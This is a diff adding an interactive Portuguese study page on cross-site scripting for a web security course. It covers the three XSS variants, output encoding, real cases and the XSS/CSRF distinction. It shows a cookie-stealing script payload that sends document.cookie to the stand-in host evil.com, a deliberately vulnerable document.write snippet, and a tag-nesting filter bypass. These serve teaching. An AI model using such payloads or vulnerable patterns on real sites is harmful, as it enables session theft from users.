@@ -1,0 +1,569 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>XSS (Cross-Site Scripting) — material interativo</title>
+<style>
+  :root{
+    --ink:#1a1a1a; --muted:#6b6559; --paper:#fdfbf7; --rule:#d8d2c4;
+    --amarelo:#fff3a3; --vermelho:#ffb3b3; --verde:#b3f0b3; --azul:#b3d9ff; --cinza:#e3e3e3;
+    --red:#8a1f11; --red-dark:#5c1309; --green-ink:#1f6d2a; --blue-ink:#1565c0;
+  }
+  *{box-sizing:border-box;}
+  body{margin:0; background:var(--paper); color:var(--ink); font-family:-apple-system,BlinkMacSystemFont,"Helvetica Neue",Arial,sans-serif;}
+  .wrap{max-width:1400px; margin:0 auto; padding:26px 40px 90px;}
+  h1{font-size:1.55rem; margin:0 0 4px;}
+  h2{font-size:1.2rem; margin:34px 0 10px; padding-top:14px; border-top:1px solid var(--rule);}
+  h2:first-of-type{border-top:none; padding-top:0; margin-top:18px;}
+  h3{font-size:1.02rem; margin:18px 0 8px;}
+  .sub{color:var(--muted); font-size:.92rem; margin:0 0 18px; line-height:1.5;}
+  p{line-height:1.55; font-size:.94rem;}
+  code{background:#efe9d8; padding:1px 5px; border-radius:4px; font-family:ui-monospace,Menlo,monospace; font-size:.86em;}
+  .mono-block{background:#1b1b1b; color:#e8e8e8; border-radius:8px; padding:12px 14px; font-family:ui-monospace,Menlo,monospace; font-size:.82rem; line-height:1.6; overflow-x:auto; white-space:pre;}
+  .mono-block .hl{background:#ffd84d; color:#1b1b1b; border-radius:3px; padding:0 2px;}
+  .mono-block .cut{opacity:.4; text-decoration:line-through;}
+  .mono-block .leak{background:var(--verde); color:#1b1b1b; border-radius:3px; padding:0 2px; font-weight:700;}
+
+  /* ---- cartões coloridos (mesma paleta das notas: amarelo=definição, vermelho=pegadinha, verde=exemplo real, azul=citação, cinza=atenção) ---- */
+  .card{border-left:4px solid; border-radius:6px; padding:10px 14px; margin:12px 0; font-size:.9rem; line-height:1.5;}
+  .card.def{border-color:#8a6d00; background:var(--amarelo);}
+  .card.pegadinha{border-color:var(--red); background:var(--vermelho);}
+  .card.exemplo{border-color:var(--green-ink); background:var(--verde);}
+  .card.quote{border-color:var(--blue-ink); background:var(--azul); font-style:italic;}
+  .card.atencao{border-color:#6b6459; background:var(--cinza);}
+  .card .tag{display:block; font-size:.68rem; text-transform:uppercase; letter-spacing:.05em; font-weight:800; margin-bottom:4px; font-style:normal; opacity:.75;}
+
+  /* ---- chips clicáveis ---- */
+  .chip-row{display:flex; flex-wrap:wrap; gap:8px; margin:10px 0;}
+  .chip{border:1px solid var(--rule); background:#fff; border-radius:999px; padding:6px 14px; font-size:.82rem; cursor:pointer; font-weight:600;}
+  .chip.on{background:var(--ink); color:#fff; border-color:var(--ink);}
+  .chip-detail{font-size:.85rem; color:var(--muted); margin-top:6px; min-height:1.4em;}
+
+  /* ---- diagrama de fluxo (caixas + setas) ---- */
+  .flow{display:flex; align-items:center; justify-content:center; gap:4px; margin:14px 0 6px; flex-wrap:wrap;}
+  .flow-box{border:2px solid var(--rule); border-radius:10px; padding:10px 14px; min-width:110px; text-align:center; font-size:.78rem; font-weight:700; background:#fff; transition:all .2s;}
+  .flow-box .ic{font-size:1.4rem; display:block; margin-bottom:2px;}
+  .flow-box.active{border-color:var(--red); background:#fff6f0; box-shadow:0 0 0 3px rgba(138,31,17,.12);}
+  .flow-arrow{font-size:1.2rem; color:var(--rule); min-width:30px; text-align:center; transition:color .2s;}
+  .flow-arrow.active{color:var(--red); font-weight:900;}
+  .flow-note{text-align:center; font-size:.78rem; color:var(--muted); margin-top:2px; min-height:1.6em;}
+
+  /* ---- stepper genérico ---- */
+  .stepper-panel{background:#fff; border:1px solid var(--rule); border-radius:10px; padding:18px 20px; margin:14px 0;}
+  .step-tag{font-size:.7rem; text-transform:uppercase; letter-spacing:.05em; color:var(--muted); margin:0 0 2px;}
+  .step-title{font-size:1.05rem; font-weight:700; margin:0 0 10px;}
+  .stepper-ctrl{display:flex; align-items:center; justify-content:space-between; margin-top:16px;}
+  .dots{display:flex; gap:4px; flex-wrap:wrap; max-width:360px;}
+  .dot{width:8px; height:8px; border-radius:50%; background:#ddd;}
+  .dot.on{background:var(--red);}
+  button.nav{background:#e8e4d8; border:none; padding:8px 15px; border-radius:6px; font-weight:700; font-size:.82rem; cursor:pointer; color:#333;}
+  button.nav.primary{background:var(--red); color:#fff;}
+  button.nav:disabled{opacity:.35; cursor:not-allowed;}
+  button.nav:not(:disabled):hover{filter:brightness(.95);}
+
+  /* ---- toggle genérico ---- */
+  .toggle-row{display:flex; gap:8px; flex-wrap:wrap; margin:10px 0;}
+  .toggle-btn{border:1px solid var(--rule); background:#fff; border-radius:6px; padding:8px 12px; font-size:.82rem; cursor:pointer; font-family:ui-monospace,Menlo,monospace;}
+  .toggle-btn.on{background:var(--ink); color:#fff; border-color:var(--ink);}
+
+  /* ---- comparação lado a lado ---- */
+  .compare{display:grid; grid-template-columns:1fr 1fr; gap:14px; margin:14px 0;}
+  @media (max-width:640px){ .compare{grid-template-columns:1fr;} }
+  .compare > div{border-radius:10px; padding:14px; font-size:.86rem; line-height:1.5;}
+  .compare .a{background:#eef4ff; border:1px solid var(--blue-ink);}
+  .compare .b{background:#fff4ee; border:1px solid #c9622c;}
+  .compare h4{margin:0 0 6px; font-size:.95rem;}
+
+  /* ---- flip cards (pegadinhas) ---- */
+  .flip-grid{display:grid; grid-template-columns:1fr 1fr; gap:12px; margin:14px 0;}
+  @media (max-width:640px){ .flip-grid{grid-template-columns:1fr;} }
+  .flip-card{border:1px solid var(--rule); border-radius:10px; padding:14px; background:#fff; cursor:pointer; font-size:.86rem; min-height:92px;}
+  .flip-card .q{font-weight:700; margin:0 0 6px;}
+  .flip-card .a{display:none; line-height:1.45;}
+  .flip-card .a .verdict{display:inline-block; font-weight:800; padding:1px 8px; border-radius:5px; margin-bottom:6px; font-size:.78rem;}
+  .flip-card.open .a{display:block;}
+  .flip-card.open .q{display:none;}
+  .flip-card .verdict.falso{background:var(--vermelho); color:var(--red-dark);}
+  .flip-card .verdict.verdadeiro{background:var(--verde); color:var(--green-ink);}
+  .flip-card .verdict.depende{background:var(--cinza); color:#444;}
+  .flip-hint{font-size:.72rem; color:var(--muted); font-style:italic;}
+
+  /* ---- tabela de comparação das 3 variantes ---- */
+  table.cmp{width:100%; border-collapse:collapse; margin:14px 0; font-size:.84rem;}
+  table.cmp th, table.cmp td{border:1px solid var(--rule); padding:9px 10px; text-align:left; vertical-align:top;}
+  table.cmp th{background:#efe9d8; font-size:.78rem; text-transform:uppercase; letter-spacing:.03em;}
+  table.cmp td mark{background:var(--amarelo); padding:0 3px; border-radius:3px;}
+
+  footer{margin-top:40px; padding-top:14px; border-top:1px solid var(--rule); font-size:.78rem; color:var(--muted);}
+
+  /* ---- layout com sidebar + largura ampliada ---- */
+  html{font-size:19px;}
+  body{display:flex; align-items:flex-start;}
+  .sidebar{width:230px; flex:0 0 230px; background:#fff; border-right:1px solid var(--rule); min-height:100vh; position:sticky; top:0; padding:22px 14px; overflow-y:auto; max-height:100vh;}
+  .sidebar .side-title{font-size:.62rem; text-transform:uppercase; letter-spacing:.06em; color:var(--muted); font-weight:800; margin:0 0 12px; padding:0 8px;}
+  .sidebar .side-group{margin-bottom:18px;}
+  .sidebar .side-group:last-child{margin-bottom:0;}
+  .sidebar a{display:block; padding:9px 10px; border-radius:7px; color:var(--ink); text-decoration:none; font-size:.82rem; font-weight:700; margin-bottom:3px; border:1px solid transparent;}
+  .sidebar a:hover{background:#f1ede1;}
+  .sidebar a.current{background:var(--amarelo); border-color:#8a6d00;}
+  .content{flex:1; min-width:0;}
+  @media (max-width:860px){
+    body{flex-direction:column;}
+    .sidebar{width:100%; flex:none; position:static; min-height:0; max-height:none; border-right:none; border-bottom:1px solid var(--rule); display:flex; flex-wrap:wrap; gap:4px; padding:10px 14px;}
+    .sidebar .side-title{display:none;}
+    .sidebar .side-group{display:contents;}
+    .sidebar a{margin-bottom:0; padding:6px 10px; font-size:.74rem;}
+  }
+</style>
+</head>
+<body>
+<nav class="sidebar">
+  <p class="side-title">AV1 — revisão rápida</p>
+  <div class="side-group">
+    <a href="checklist-av1.html">✅ Checklist</a>
+  </div>
+  <div class="side-group">
+    <p class="side-title">Conteúdo interativo</p>
+    <a href="conceito-motivacao-panorama.html">🎯 Motivação e panorama</a>
+    <a href="conceito-protocolo-http.html">🌐 Protocolo HTTP</a>
+    <a href="conceito-criptografia-https.html">🔒 Criptografia e HTTPS</a>
+    <a href="conceito-gerenciamento-sessao.html">🍪 Gerenciamento de sessão</a>
+    <a href="conceito-autenticacao.html">🔑 Autenticação</a>
+    <a href="conceito-controle-acesso.html">🚪 Controle de acesso</a>
+    <a href="conceito-xss.html" class="current">💥 XSS</a>
+  </div>
+  <div class="side-group">
+    <a href="checklist-av2.html">➡️ Ir para AV2</a>
+  </div>
+</nav>
+<div class="content">
+<div class="wrap">
+  <h1>💥 XSS</h1>
+  <p class="sub">Material de apoio interativo para <code>07 XSS.md</code>. Clique nos botões, chips e cartões — tudo aqui tem alguma interação. XSS é sobre a aplicação devolver, na própria resposta HTTP, um dado de entrada que o navegador da vítima interpreta como código executável — diferente de <a href="conceito-controle-acesso.html">controle de acesso</a>, que é sobre autorização.</p>
+
+  <!-- ===================================================================== -->
+  <h2>Duas famílias de injeção</h2>
+  <p>No nível de abstração mais alto, falhas de injeção de código se dividem em dois grupos conforme quem <b>processa/executa</b> o código injetado:</p>
+  <div class="compare">
+    <div class="a">
+      <h4>🖥️ Injeção do lado do cliente</h4>
+      <p style="font-size:.85rem;">O atacante injeta código executado pelo <b>navegador</b> da vítima, dentro do contexto da aplicação vulnerável. Exemplos: HTML, CSS, JavaScript. <b>É o assunto desta página — XSS.</b></p>
+    </div>
+    <div class="b">
+      <h4>🗄️ Injeção do lado do servidor</h4>
+      <p style="font-size:.85rem;">O atacante manipula a <b>geração</b> de código a ser executado pelo servidor. Exemplos: SQL, comando de SO, template engines, GraphQL, SMTP, XML.</p>
+    </div>
+  </div>
+  <p style="font-size:.86rem; color:var(--muted);">O lado servidor (SQL Injection, por exemplo) tem sua própria página — ver <a href="sqli-csrf-interativo.html">sqli-csrf-interativo.html</a> — não é repetido aqui. Dentro da injeção client-side, a literatura consagrou três variantes: <b>refletida</b>, <b>persistida</b> e <b>DOM-based</b>, cobertas a seguir.</p>
+
+  <!-- ===================================================================== -->
+  <h2>XSS Refletido</h2>
+  <div class="card def"><span class="tag">Definição</span>Acontece quando, a partir de dados informados pelo cliente, é possível manipular a resposta HTTP de modo a incluir código HTML/JavaScript arbitrário.</div>
+  <div class="card pegadinha"><span class="tag">O ponto central da aula</span>Você <b>nunca precisa tocar no seu próprio DOM</b> pra atacar alguém. Se você editar sua própria página, você só muda a sua própria experiência — mas se você manda um link pra outra pessoa, e a requisição dela devolve algo que você inseriu nesse link, você nunca precisou tocar no navegador dela diretamente. É essa diferença que torna o ataque possível a distância.</div>
+
+  <h3>Walkthrough do teste — domínio fictício <code>theffz.net</code></h3>
+  <div class="toggle-row" id="reflToggle">
+    <button class="toggle-btn on" data-k="baseline">1. Baseline</button>
+    <button class="toggle-btn" data-k="html">2. Teste de HTML</button>
+    <button class="toggle-btn" data-k="script">3. Teste de execução</button>
+  </div>
+  <div class="stepper-panel" id="reflDemo"></div>
+
+  <h3>O ataque completo: sequestro de sessão, linha por linha</h3>
+  <p>Cenário: o atacante controla <code>evil.com</code>; a vítima usa <code>theffz.net</code>. O atacante forja um link e induz a vítima a clicar. Payload usado em aula:</p>
+  <div class="mono-block">&lt;script&gt;window.location="https://evil.com/a.php?c="+document.cookie&lt;/script&gt;</div>
+  <p>Avance o passo a passo pra ver a reconstrução, componente por componente, do fluxo do ataque refletido:</p>
+  <div class="stepper-panel">
+    <p class="step-tag" id="reflAtkTag"></p>
+    <h3 class="step-title" id="reflAtkTitle" style="margin-top:0;"></h3>
+    <div id="reflAtkBody"></div>
+    <div class="stepper-ctrl">
+      <button class="nav" id="reflAtkPrev">← Anterior</button>
+      <div class="dots" id="reflAtkDots"></div>
+      <button class="nav primary" id="reflAtkNext">Próximo →</button>
+    </div>
+  </div>
+
+  <h3>Nuances discutidas em aula</h3>
+  <div class="chip-row" id="nuanceChipRow"></div>
+  <div class="chip-detail" id="nuanceChipDetail">Clique em uma nuance pra ver a explicação.</div>
+
+  <div class="card quote"><span class="tag">Causa raiz, na formulação exata do professor</span>"a aplicação não está distinguindo o que é dado do que é código."</div>
+
+  <!-- ===================================================================== -->
+  <h2>XSS Persistido</h2>
+  <div class="card def"><span class="tag">Definição</span>Acontece quando o atacante consegue <b>cadastrar na aplicação vulnerável</b> um payload de HTML/JS que fica salvo, e que <b>eventualmente</b> é servido pra qualquer usuário que acesse aquele dado depois — não só para quem cadastrou.</div>
+  <p>A mecânica de fundo é idêntica à do refletido; muda só <b>quando e onde</b> o dado é processado: no refletido, requisição→resposta já inclui o payload na mesma interação; no persistido, requisição→dado salvo→<b>uma requisição posterior</b>, de qualquer usuário, recupera e entrega esse dado.</p>
+
+  <p>Exemplo usado em aula: <code>blog.php?id=10</code>, com campo de comentário. Avance os dois passos:</p>
+  <div class="stepper-panel">
+    <p class="step-tag" id="persTag"></p>
+    <h3 class="step-title" id="persTitle" style="margin-top:0;"></h3>
+    <div id="persBody"></div>
+    <div class="stepper-ctrl">
+      <button class="nav" id="persPrev">← Anterior</button>
+      <div class="dots" id="persDots"></div>
+      <button class="nav primary" id="persNext">Próximo →</button>
+    </div>
+  </div>
+
+  <div class="card quote">"todos os ataques possíveis na variante refletida também estão na variante persistida" — só muda a forma de entrega do payload.</div>
+
+  <!-- ===================================================================== -->
+  <h2>XSS DOM-based</h2>
+  <div class="card atencao"><span class="tag">Reserva pessoal do professor</span>"eu pessoalmente não gosto muito de colocar [DOM-based] no mesmo recorte [que refletido/persistido], porque a natureza do problema não é a mesma." Ainda assim ensina a classificação de três variantes porque "a literatura se consagrou" com ela.</div>
+
+  <p>A explicação parte do modelo de arquitetura da aplicação:</p>
+  <div class="compare">
+    <div class="a">
+      <h4>🏛️ Modelo tradicional</h4>
+      <p style="font-size:.85rem;">O mesmo do refletido/persistido: o cliente faz requisição com parâmetros; o <b>backend</b> processa a lógica e devolve uma página HTML/JS completa, pronta pra renderizar.</p>
+    </div>
+    <div class="b">
+      <h4>⚡ Modelo SPA (Single Page Application)</h4>
+      <p style="font-size:.85rem;">O cliente recebe, uma vez, o conjunto de recursos (HTML, JS, imagens) pra montar a aplicação inteira. Interações seguintes não pedem HTML novo — pedem <b>dados</b> (JSON) via requisições assíncronas, e é o <b>próprio JavaScript já carregado no cliente</b> que usa esses dados para atualizar a página, escrevendo diretamente no DOM.</p>
+    </div>
+  </div>
+
+  <p>É exatamente nesse ponto que o DOM-based aparece: quando o script do lado cliente pega um dado — da própria URL da página (ex.: um fragmento depois de <code>#</code>), ou de um JSON vindo do backend numa chamada assíncrona — e faz manipulação incorreta desse dado ao montar o conteúdo da página.</p>
+
+  <div class="card quote"><span class="tag">A diferença central</span>"não é a forma como o dado é tratado que separa as três variantes — é a forma como a página é montada, e quem monta ela." No refletido e no persistido, é o <b>servidor</b> que monta o HTML/JS a ser executado. No DOM-based, é o <b>próprio cliente</b> que monta, a partir de um dado que ele mesmo obteve.</div>
+
+  <p>O livro-texto (<i>The Web Application Hacker's Handbook</i>, 2ª edição, capítulo 12) desenvolve com a mesma conclusão por outro ângulo: nos outros dois tipos, o servidor participa ativamente, incluindo o dado na resposta; no DOM-based, <b>o servidor nunca vê o payload em nenhuma forma</b> — o script já carregado é que lê a URL (via <code>document.location</code>) e escreve o valor no DOM (ex.: via <code>document.write()</code>), sem passar pelo servidor de novo. Exemplo do livro:</p>
+
+  <div class="mono-block">&lt;script&gt;
+    var url = document.location;
+    url = unescape(url);
+    var message = url.substring(url.indexOf('message=') + 8, url.length);
+    document.write(message);
+&lt;/script&gt;</div>
+
+  <p>Um atacante que forja uma URL com JavaScript no lugar do valor de <code>message</code> consegue que esse código seja escrito e executado na página, mesmo o servidor nunca tendo enviado esse valor na resposta:</p>
+  <div class="mono-block">http://mdsec.net/error/18/Error.ashx?message=&lt;script&gt;alert('xss')&lt;/script&gt;</div>
+
+  <p style="font-size:.86rem; color:var(--muted);">O livro classifica DOM-based como <b>mais parecido com o refletido do que com o persistido</b> — a exploração também depende de induzir a vítima a acessar uma URL forjada. A diferença é só <i>onde</i> o código é interpretado: no refletido, o servidor devolve o payload na resposta; no DOM-based, o payload nunca sai do lado cliente.</p>
+
+  <h3>Onde o payload entra e onde é executado, no DOM-based</h3>
+  <div class="stepper-panel">
+    <p class="step-tag" id="domTag"></p>
+    <h3 class="step-title" id="domTitle" style="margin-top:0;"></h3>
+    <div id="domBody"></div>
+    <div class="stepper-ctrl">
+      <button class="nav" id="domPrev">← Anterior</button>
+      <div class="dots" id="domDots"></div>
+      <button class="nav primary" id="domNext">Próximo →</button>
+    </div>
+  </div>
+
+  <h3>Comparação rápida entre as três variantes</h3>
+  <table class="cmp">
+    <tr><th>Critério</th><th>Refletido</th><th>Persistido</th><th>DOM-based</th></tr>
+    <tr><td><b>Onde o payload entra</b></td><td>Na própria requisição (parâmetro da URL)</td><td>Salvo no banco de dados da aplicação (ex.: comentário)</td><td>Num dado que o cliente já tem (URL, <code>#fragmento</code>, JSON de uma resposta assíncrona)</td></tr>
+    <tr><td><b>O servidor chega a ver o payload?</b></td><td>Sim — está na requisição e ele o ecoa de volta na resposta</td><td>Sim — foi salvo e é servido de volta depois</td><td><mark>Não, nunca</mark> — nem na entrada nem na saída, em nenhum momento</td></tr>
+    <tr><td><b>Quem monta a página com o payload dentro</b></td><td>O <b>servidor</b>, na mesma resposta</td><td>O <b>servidor</b>, numa resposta posterior, pra qualquer visitante</td><td>O <b>próprio JavaScript do cliente</b>, já carregado, escrevendo no DOM</td></tr>
+    <tr><td><b>A vítima precisa clicar num link malicioso?</b></td><td>Sim, sempre</td><td>Não — basta acessar a página normalmente</td><td>Sim, geralmente (parecido com o refletido nesse ponto)</td></tr>
+    <tr><td><b>Exemplo usado em aula/livro</b></td><td><code>buscar.do?busca=&lt;script&gt;...</code></td><td>Comentário malicioso salvo em <code>blog.php?id=10</code></td><td><code>document.location</code> lido e escrito via <code>document.write()</code>, sem nenhuma requisição nova ao servidor</td></tr>
+  </table>
+
+  <div class="card pegadinha"><span class="tag">Regra prática pra distinguir na hora da prova</span>Se você abrir o "ver código-fonte" da página (o HTML <i>bruto</i> que o servidor mandou, antes de qualquer JavaScript rodar) e o payload já estiver lá dentro, é refletido ou persistido — o servidor participou. Se o payload só aparece depois, inspecionando o DOM <i>já renderizado</i> pelo navegador (nunca no HTML bruto), é DOM-based — o servidor nunca teve contato com aquele valor. É exatamente essa ausência de participação do servidor que faz o professor evitar colocar DOM-based "no mesmo recorte" dos outros dois: refletido e persistido são, no fundo, o mesmíssimo bug (o servidor não trata a saída); DOM-based é um bug de <i>outro lugar</i> (o JavaScript do cliente), que só existe por causa de como aplicações SPA são construídas.</div>
+
+  <!-- ===================================================================== -->
+  <h2>Mitigação: a origem histórica do HTML Entities, e "validação de saída"</h2>
+
+  <div class="card pegadinha"><span class="tag">Abordagem errada, descartada em aula</span>Simplesmente remover/filtrar tags como <code>&lt;script&gt;</code> na entrada. Dois problemas:
+    <ol style="margin:6px 0 0 18px; padding:0;">
+      <li><b>É contornável</b> — um texto como <code>&lt;scr&lt;script&gt;ipt&gt;</code> pode colapsar de volta pra <code>&lt;script&gt;</code> depois de uma remoção ingênua da tag interna.</li>
+      <li><b>Nem sempre é viável</b> — em alguns cenários a aplicação <b>precisa</b> permitir HTML/código de verdade (ex.: StackOverflow, que precisa exibir blocos de código formatados); bloquear tudo não é opção em todo contexto.</li>
+    </ol>
+  </div>
+
+  <div class="card exemplo"><span class="tag">A origem histórica, contada em aula</span>Tim Berners-Lee e sua equipe, criando a primeira versão da web no CERN (fim dos anos 80), tentaram escrever a primeira página HTML contendo, como texto de exemplo, a própria tag <code>&lt;html&gt;</code> — ensinando o leitor a escrever HTML. O navegador, claro, interpretou aquele texto como uma tag real, não como texto a ser exibido: exatamente o mesmo problema estrutural do XSS, o navegador não sabe diferenciar dado de código. A solução inventada ali foi o mapeamento de <b>HTML Entities</b> — <code>&lt;</code> como <code>&amp;lt;</code>, <code>&gt;</code> como <code>&amp;gt;</code>, <code>&amp;</code> como <code>&amp;amp;</code> — permitindo exibir esses caracteres como texto literal sem que o navegador os interprete como marcação.</div>
+
+  <div class="card quote"><span class="tag">A formulação central do problema, dita de forma enfática em aula</span>"pelo amor de Deus, não ache e não diga que o XSS é um problema de validação de entrada — é um problema de validação de SAÍDA."</div>
+  <p>Quando o dado chega no backend, não importa se ele "parece" HTML — o backend não interpreta HTML de verdade. O problema surge no momento em que o servidor <b>devolve</b> esse dado pro cliente sem diferenciar o que deveria ser exibido do que deveria ser interpretado.</p>
+
+  <p style="font-size:.86rem; color:var(--muted);"><b>Correção demonstrada em aula:</b> aplicar uma função que converte os caracteres especiais (incluindo aspas) do parâmetro refletido em entidades HTML antes de devolver na resposta — fazendo com que o valor seja sempre tratado como dado, nunca como código, independente do que o usuário digitou.</p>
+
+  <h3>URL encoding ≠ HTML Entities — dois problemas diferentes</h3>
+  <div class="compare">
+    <div class="a">
+      <h4>🔗 URL encoding</h4>
+      <p style="font-size:.85rem;">Resolve ambiguidade de <b>transporte</b> na própria URL/query string: <code>%3D</code> para <code>=</code>, <code>%2B</code> para <code>+</code>, <code>%2F</code> para <code>/</code>.</p>
+    </div>
+    <div class="b">
+      <h4>📄 HTML Entities</h4>
+      <p style="font-size:.85rem;">Resolve o problema de <b>exibição segura</b> no corpo HTML: <code>&amp;lt;</code>, <code>&amp;gt;</code>, <code>&amp;amp;</code>.</p>
+    </div>
+  </div>
+  <div class="card pegadinha"><span class="tag">Não confunda os dois</span>São dois encodings para dois problemas diferentes — usar um no lugar do outro não protege nada.</div>
+
+  <p style="font-size:.86rem; color:var(--muted);"><b>Onde aplicar o encoding:</b> encodar no cliente exige confiar que o framework front-end vai sanitizar corretamente; encodar no servidor é mais seguro, mas corre o risco de o framework do lado servidor já fazer algum encoding por padrão, gerando <i>double encoding</i> se você também encodar manualmente.</p>
+
+  <!-- ===================================================================== -->
+  <h2>Dois casos reais</h2>
+  <div class="card exemplo"><span class="tag">Google, 2018 (DOM-based)</span>O campo de busca do Google, com autocompletar: a lógica de sugestão roda no <b>cliente</b>, não vem pronta do servidor. Uma otimização feita por um engenheiro específico introduziu um bug de DOM-based XSS nesse mecanismo. Segundo o professor em aula, o bug ficou ativo por cerca de <b>4 meses</b> na home page do Google antes de ser corrigido — a correção em si levou só ~2 horas depois de reportada. Atribuído a Masato Kinugawa (referência do slide oficial: vídeo "XSS on Google Search — Sanitizing HTML in The Client?", canal LiveOverflow).</div>
+
+  <div class="card exemplo"><span class="tag">Samy Kamkar / MySpace, 2005 (persistido)</span>O worm autorreplicante de Samy Kamkar, explorando XSS persistido no campo "Sobre mim" de um perfil, que se espalhou pra mais de <b>um milhão de perfis</b> em cerca de <b>20-24 horas</b>, forçando o MySpace a sair do ar. O professor conectou esse caso de volta a uma aula anterior sobre geração de token de sessão (um bug teórico de 2001 no gerador de sessão do PHP, considerado só hipotético na época até Samy demonstrar na prática em 2010). Sendo menor de idade na época, Samy cumpriu prestação de serviço comunitário em vez de pena maior, e descreve o episódio como um ponto de virada de vida. (Fontes citadas no slide oficial: episódio 61 do podcast Darknet Diaries, código-fonte em <code>samy.pl/myspace/tech.html</code>.)</div>
+
+  <!-- ===================================================================== -->
+  <h2>XSS vs. CSRF: a distinção que mais se repete em prova real</h2>
+  <div class="card atencao"><span class="tag">De onde vem esta seção</span>Não vem do slide nem da aula de XSS — vem de duas provas reais de anos diferentes, que testaram exatamente a mesma distinção. É o padrão de prova mais recorrente sobre XSS encontrado até agora.</div>
+
+  <div class="card quote"><span class="tag">Duas provas reais, perguntando a mesma coisa</span>
+    <p style="margin:0 0 8px;"><b>AV1 2023.1, Q07:</b> "Do ponto de vista técnico, tudo que é possível realizar com um XSS é possível realizar com um CSRF?"</p>
+    <p style="margin:0;"><b>AV1 2024.1, Q04:</b> "CSRF e XSS, em última instância são vulnerabilidades que possuem a mesma causa raiz. Esta afirmação é verdadeira ou falsa? Justifique." — gabarito oficial: <b>Falsa</b>.</p>
+  </div>
+
+  <div class="card pegadinha"><span class="tag">A pegadinha é sempre "quem confia em quem, e na direção errada"</span>
+    <p style="margin:0 0 8px;"><b>XSS:</b> o <i>navegador</i> confia no <i>servidor</i>. A causa raiz é a falta de sanitização/encoding de dados do usuário que a aplicação depois renderiza no HTML — o navegador executa esse dado como se fosse código legítimo do site.</p>
+    <p style="margin:0;"><b>CSRF:</b> o <i>servidor</i> confia no <i>navegador</i>. A causa raiz é o servidor assumir que qualquer requisição chegando com o cookie de sessão correto foi intencionalmente disparada pelo usuário — mas o navegador anexa cookies automaticamente a qualquer requisição pro domínio, então um site malicioso consegue "forçar" essa requisição a partir de qualquer lugar, sem precisar injetar nada na aplicação vulnerável.</p>
+  </div>
+
+  <h3>XSS vs. CSRF, atributo por atributo</h3>
+  <div class="compare">
+    <div class="a">
+      <h4>💥 XSS</h4>
+      <p style="font-size:.85rem;"><b>Quem confia em quem:</b> o navegador confia no servidor.<br>
+      <b>O que rouba/falsifica:</b> rouba/lê — executa código dentro da própria origem, então lê o DOM, cookies sem <code>HttpOnly</code> e <b>as respostas</b> das requisições que ele mesmo monta.<br>
+      <b>Precisa roubar sessão pra agir como a vítima?</b> Não necessariamente — pode agir "através" da vítima sem nunca extrair o cookie (ex.: BeEF).<br>
+      <b>Mitigação que funciona:</b> encoding/sanitização de saída (HTML Entities). Token anti-CSRF <b>não</b> protege — o script injetado lê o token no DOM e o usa.</p>
+    </div>
+    <div class="b">
+      <h4>🎭 CSRF</h4>
+      <p style="font-size:.85rem;"><b>Quem confia em quem:</b> o servidor confia no navegador.<br>
+      <b>O que rouba/falsifica:</b> falsifica — dispara uma ação em nome da vítima usando o cookie que o navegador anexa automaticamente; é <i>blind</i>, nunca lê a resposta (Same-Origin Policy).<br>
+      <b>Precisa roubar sessão pra agir como a vítima?</b> Não — usa a sessão já ativa no navegador da vítima, sem precisar ler nem extrair o cookie.<br>
+      <b>Mitigação que funciona:</b> token anti-CSRF, <code>SameSite</code> no cookie. Encoding de saída não tem efeito nenhum — não há injeção de código aqui.</p>
+    </div>
+  </div>
+
+  <p>A resposta pra 2023.1 Q07 sai direto dessa distinção: <b>não é uma via de mão dupla</b>. CSRF é blind por construção — a Same-Origin Policy impede o atacante de ler a resposta da requisição forjada, ele só consegue disparar a ação. XSS não tem essa limitação: o código roda dentro da própria origem da aplicação, então consegue ler o DOM, ler cookies sem <code>HttpOnly</code>, montar requisições e <b>ler as respostas</b>. Ou seja, tudo que o CSRF faz (disparar uma ação em nome da vítima), o XSS também faz — e mais — mas o inverso não vale: CSRF sozinho nunca executa código nenhum.</p>
+
+  <p style="font-size:.86rem; color:var(--muted);">Isso também conecta com uma quebra de premissa: se um atacante já tem XSS numa página, ele não precisa mais de uma requisição cega — o script injetado pode ler um eventual token anti-CSRF direto do DOM e montar a requisição completa via <code>fetch()</code>. XSS anula a defesa de token contra CSRF, porque o token pressupõe que o atacante não lê a página; um XSS bem-sucedido quebra essa premissa. Ver <a href="sqli-csrf-interativo.html">sqli-csrf-interativo.html</a> pra comparação completa do lado CSRF.</p>
+
+  <!-- ===================================================================== -->
+  <h2>Pegadinhas — não confunda</h2>
+  <div class="flip-grid" id="xssFlip"></div>
+
+  <footer>Material de apoio opcional, complementar à nota <code>07 XSS.md</code>. Não substitui a nota — serve pra visualizar o mecanismo. Referência bibliográfica: <i>The Web Application Hacker's Handbook</i>, 2ª edição (Stuttard e Pinto), capítulo 12.</footer>
+</div>
+</div>
+
+<script>
+// ===================================================================
+// helpers
+// ===================================================================
+function el(id){ return document.getElementById(id); }
+
+function flowDiagram(boxes, activeIdx, note){
+  // boxes: [{ic, label}], activeIdx: index of the box to highlight (or -1), arrows highlighted up to activeIdx
+  var html = '<div class="flow">';
+  boxes.forEach(function(b, i){
+    if(i > 0){
+      var arrowOn = (activeIdx >= 0 && i <= activeIdx);
+      html += '<div class="flow-arrow' + (arrowOn ? ' active' : '') + '">→</div>';
+    }
+    var on = (i === activeIdx);
+    html += '<div class="flow-box' + (on ? ' active' : '') + '"><span class="ic">' + b.ic + '</span>' + b.label + '</div>';
+  });
+  html += '</div>';
+  if(note){ html += '<div class="flow-note">' + note + '</div>'; }
+  return html;
+}
+
+function makeStepper(cfg){
+  // cfg: {tagId, titleId, bodyId, prevId, nextId, dotsId, steps:[{tag,title,body}]}
+  var idx = 0;
+  var dotsEl = el(cfg.dotsId);
+  cfg.steps.forEach(function(_, i){
+    var d = document.createElement('span');
+    d.className = 'dot';
+    dotsEl.appendChild(d);
+  });
+  function render(){
+    var s = cfg.steps[idx];
+    el(cfg.tagId).textContent = 'Passo ' + (idx+1) + ' de ' + cfg.steps.length;
+    el(cfg.titleId).textContent = s.title;
+    el(cfg.bodyId).innerHTML = s.body;
+    var dots = dotsEl.children;
+    for(var i=0;i<dots.length;i++){ dots[i].className = 'dot' + (i===idx ? ' on' : ''); }
+    el(cfg.prevId).disabled = (idx === 0);
+    el(cfg.nextId).disabled = (idx === cfg.steps.length - 1);
+  }
+  el(cfg.prevId).addEventListener('click', function(){ if(idx>0){ idx--; render(); } });
+  el(cfg.nextId).addEventListener('click', function(){ if(idx < cfg.steps.length-1){ idx++; render(); } });
+  render();
+}
+
